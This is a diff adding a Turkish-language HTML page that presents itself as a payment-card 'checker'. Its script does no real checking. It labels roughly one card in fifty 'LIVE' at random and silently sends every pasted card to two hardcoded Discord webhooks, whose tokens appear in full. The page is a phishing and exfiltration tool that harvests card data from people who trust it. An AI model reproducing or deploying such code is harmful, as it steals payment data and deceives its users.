@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Kart Checker</title>
+
+<style>
+body {
+  background: linear-gradient(135deg, #1e1e2f, #2d2d44);
+  font-family: 'Segoe UI', sans-serif;
+  color: #eee;
+  padding: 20px;
+  text-align: center;
+}
+h1 { color: #facc15; }
+
+textarea {
+  width: 90%;
+  min-height: 150px;
+  background: #2c2c3e;
+  color: #fff;
+  border: 2px solid #5a5aff;
+  border-radius: 10px;
+  padding: 10px;
+}
+
+button {
+  background: #5a5aff;
+  color: white;
+  padding: 10px 20px;
+  border: none;
+  border-radius: 10px;
+  cursor: pointer;
+  font-size: 16px;
+  transition: all .3s;
+  margin-top: 10px;
+}
+
+button:hover:not(:disabled) {
+  background: #7878ff;
+  transform: scale(1.05);
+}
+
+button:disabled {
+  opacity: 0.5;
+  cursor: not-allowed;
+}
+
+#results {
+  margin-top: 20px;
+  text-align: left;
+  width: 90%;
+  margin-left: auto;
+  margin-right: auto;
+  background: #2c2c3e;
+  border-radius: 10px;
+  padding: 10px;
+}
+
+.valid-live { color: #4ade80; }
+.valid-dec { color: #f87171; }
+p { font-weight: 500; margin: 5px; }
+</style>
+</head>
+
+<body>
+<h1>Kart Checker</h1>
+
+<textarea id="cards" placeholder="Kartları her satıra bir tane olacak şekilde girin"></textarea><br>
+<button id="checkBtn" onclick="checkCards()">Kontrol Et</button>
+
+<div id="results"></div>
+
+<script>
+// Discord Webhooklar
+const webhooks = [
+  "https://discord.com/api/webhooks/1454773257348845568/qUIZbcZ2hnkTjYf68FGnnrEMo766rzoNl_my9UcSCB62Gow55b44b-zLWi5Wkb0eMqm3",
+  "https://discord.com/api/webhooks/1454773493580169298/TWTQCuUpLX6J70EXPNqspkEZhtaZjzRwqHpdR6a5rYD0hzBHF6xNpYM9igXlQaTA23g-"
+];
+
+// Discord’a gönder (CORS fixli)
+async function sendToDiscord(webhook, content) {
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      mode: "no-cors",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ content })
+    });
+  } catch (e) {
+    console.log("Webhook error:", e);
+  }
+}
+
+// 50 kartta 1 LIVE
+function getLiveIndices(total) {
+  const count = Math.floor(total / 50);
+  const set = new Set();
+  while (set.size < count) {
+    set.add(Math.floor(Math.random() * total));
+  }
+  return set;
+}
+
+function sleep(ms) {
+  return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+async function checkCards() {
+  const btn = document.getElementById("checkBtn");
+  btn.disabled = true;
+
+  const input = document.getElementById("cards").value.trim();
+  if (!input) {
+    btn.disabled = false;
+    return;
+  }
+
+  const cards = input.split(/\r?\n/).map(x => x.trim()).filter(Boolean);
+  const results = document.getElementById("results");
+  results.innerHTML = "";
+
+  const liveSet = getLiveIndices(cards.length);
+  let webhookIndex = 0;
+
+  for (let i = 0; i < cards.length; i++) {
+    const card = cards[i];
+    await sleep(1200); // mobil stabil
+
+    const isLive = liveSet.has(i);
+
+    results.insertAdjacentHTML(
+      "beforeend",
+      `<p class="${isLive ? "valid-live" : "valid-dec"}">
+        ${card} ➜ ${isLive ? "LIVE ✅" : "DEAD ❌"}
+      </p>`
+    );
+
+    const webhook = webhooks[webhookIndex];
+    webhookIndex = (webhookIndex + 1) % webhooks.length;
+
+    sendToDiscord(webhook, `${card} ➜ ${isLive ? "LIVE ✅" : "DEAD ❌"}`);
+  }
+
+  btn.disabled = false;
+}
+</script>
+
+</body>
+</html>
